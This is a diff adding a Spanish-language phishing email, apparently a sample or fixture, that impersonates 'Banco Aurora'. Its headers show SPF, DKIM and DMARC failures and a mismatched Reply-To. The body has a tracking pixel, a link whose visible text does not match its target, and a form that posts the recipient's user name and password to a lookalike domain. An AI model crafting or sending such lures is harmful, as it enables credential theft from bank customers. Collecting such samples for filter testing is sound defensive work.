@@ -1,0 +1,37 @@
+Return-Path: <bounce@mailer-masivo.top>
+Received: from mx1.correo.test (mx1.correo.test [192.0.2.20])
+	by buzon.correo.test with LMTP; Wed, 4 Dec 2024 03:41:19 +0100
+Received: from vps-4471.hosting-barato.test ([198.51.100.77])
+	by mx1.correo.test with ESMTP id 99c1e0; Wed, 4 Dec 2024 03:41:17 +0100
+Authentication-Results: mx1.correo.test;
+	spf=fail (correo.test: 198.51.100.77 no autorizado) smtp.mailfrom=mailer-masivo.top;
+	dkim=none (mensaje sin firmar);
+	dmarc=fail (p=none) header.from=bancoaurora-seguridad.xyz
+From: "Banco Aurora - Seguridad" <alertas@bancoaurora-seguridad.xyz>
+Reply-To: verificacion.aurora@gmail.com
+To: lucia.perez@correo.test
+Subject: =?UTF-8?B?4pqg77iPIFR1IGN1ZW50YSBoYSBzaWRvIGJsb3F1ZWFkYQ==?=
+Date: Wed, 4 Dec 2024 03:41:10 +0100
+Message-ID: <a81f-3399@vps-4471.hosting-barato.test>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: quoted-printable
+
+<html><body>
+<img src=3D"http://198.51.100.77/track.gif?id=3Dlucia" width=3D"1" height=
+=3D"1">
+<h2>Banco Aurora</h2>
+<p>Estimado cliente:</p>
+<p>Hemos detectado un acceso no autorizado y su cuenta ha sido <b>bloqueada=
+</b>. Para evitar el cierre definitivo debe verificar sus datos en las pr=
+=C3=B3ximas 24 horas.</p>
+<p><a href=3D"http://bancoaurora-verificacion.top/acceso/login.php">https:/=
+/www.bancoaurora.example/seguridad</a></p>
+<form action=3D"http://bancoaurora-verificacion.top/acceso/enviar.php" met=
+hod=3D"post">
+Usuario: <input name=3D"usuario"> Clave: <input name=3D"clave" type=3D"pass=
+word">
+<button>Verificar</button>
+</form>
+<p>Departamento de Seguridad<br>Banco Aurora</p>
+</body></html>
